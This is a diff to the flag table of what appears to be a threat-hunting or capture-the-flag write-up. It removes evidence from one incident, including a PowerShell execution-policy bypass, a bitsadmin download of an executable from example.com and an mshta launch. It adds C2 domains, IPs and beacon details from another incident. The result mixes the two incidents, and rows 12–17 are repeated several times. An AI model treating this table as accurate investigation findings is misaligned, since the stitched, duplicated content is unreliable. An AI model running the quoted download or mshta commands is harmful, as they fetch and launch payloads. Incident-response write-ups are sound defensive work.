@@ -27,14 +27,14 @@ The primary objective was to reconstruct the adversary's activities and provide 
 
 | Flag # | Objective | Value |
 |--------|-----------|-------|
-| **Start** | First suspicious machine | `michaelvm` |
-| **1** | The Suspicious Process | `"powershell.exe" -ExecutionPolicy Bypass -File "C:\Users\Mich34L_id\CorporateSim\Investments\Crypto\wallet_gen_0.ps1"` |
-| **2** | Recon binary hash (SHA256) | `badf4752413cb0cbdc03fb95820ca167f0cdc63b597ccdb5ef43111180e088b0` |
-| **3** | Sensitive document accessed | `QuarterlyCryptoHoldings.docx` |
-| **4** | Last access timestamp | `2025-06-16T06:12:28.2856483Z` |
-| **5** | bitsadmin command | `"bitsadmin.exe" /transfer job1 https://example.com/crypto_toolkit.exe C:\Users\MICH34~1\AppData\Local\Temp\market_sync.exe"` |
-| **6** | Suspicious payload | `ledger_viewer.exe` |
-| **7** | mshta command | `"mshta.exe" C:\Users\MICH34~1\AppData\Local\Temp\client_update.hta"` |
+| **Start** | First suspicious machine | `NL-WS01` |
+| **1** | The Suspicious Process | `\Users\sarah.cole.NL-WS01\Downloads\svchost1.exe` |
+| **2** | C2 domain | `egravy.com` |
+| **3** | C2 addresses | `5.182.33.151, 185.196.9.213` |
+| **4** | Transport channel (port) | `80` |
+| **5** | Delivering application | `"msedge.exe (\Program Files (x86)\Microsoft\Edge\Application\msedge.exe)"` |
+| **6** | Beacon creation time | `2026-10-15T10:07:52.353Z` |
+| **7** |Beacon session ID | `"2"` |
 | **8** | SHA1 of ADS payload | `801262e122db6a2e758962896f260b55bbd0136a` |
 | **9** | Registry autorun path | `HKEY_CURRENT_USER\S-1-5-21-2654874317-2279753822-948688439-500\SOFTWARE\Microsoft\Windows\CurrentVersion\Run` |
 | **10** | Scheduled task name | `MarketHarvestJob` |
@@ -45,6 +45,25 @@ The primary objective was to reconstruct the adversary's activities and provide 
 | **15** | Final exfil destination IP | `104.22.69.199` |
 | **16** | PowerShell downgrade timestamp | `2025-06-18T10:52:59.0847063Z` |
 | **17** | Log clearing timestamp | `2025-06-18T10:52:33.3030998Z` |
+| **12** | Lateral movement timestamp | `2025-06-17T03:00:49.525038Z` |
+| **13** | Targeted file hash (SHA256) | `b4f3a56312dd19064ca89756d96c6e47ca94ce021e36f818224e221754129e98` |
+| **14** | Exfiltration process MD5 | `2e5a8590cf6848968fc23de3fa1e25f1` |
+| **15** | Final exfil destination IP | `104.22.69.199` |
+| **16** | PowerShell downgrade timestamp | `2025-06-18T10:52:59.0847063Z` |
+| **17** | Log clearing timestamp | `2025-06-18T10:52:33.3030998Z` |
+| **12** | Lateral movement timestamp | `2025-06-17T03:00:49.525038Z` |
+| **13** | Targeted file hash (SHA256) | `b4f3a56312dd19064ca89756d96c6e47ca94ce021e36f818224e221754129e98` |
+| **14** | Exfiltration process MD5 | `2e5a8590cf6848968fc23de3fa1e25f1` |
+| **15** | Final exfil destination IP | `104.22.69.199` |
+| **16** | PowerShell downgrade timestamp | `2025-06-18T10:52:59.0847063Z` |
+| **17** | Log clearing timestamp | `2025-06-18T10:52:33.3030998Z` |
+| **12** | Lateral movement timestamp | `2025-06-17T03:00:49.525038Z` |
+| **13** | Targeted file hash (SHA256) | `b4f3a56312dd19064ca89756d96c6e47ca94ce021e36f818224e221754129e98` |
+| **14** | Exfiltration process MD5 | `2e5a8590cf6848968fc23de3fa1e25f1` |
+| **15** | Final exfil destination IP | `104.22.69.199` |
+| **16** | PowerShell downgrade timestamp | `2025-06-18T10:52:59.0847063Z` |
+| **17** | Log clearing timestamp | `2025-06-18T10:52:33.3030998Z` |
+
 
 ---
 ## Flag by Flag
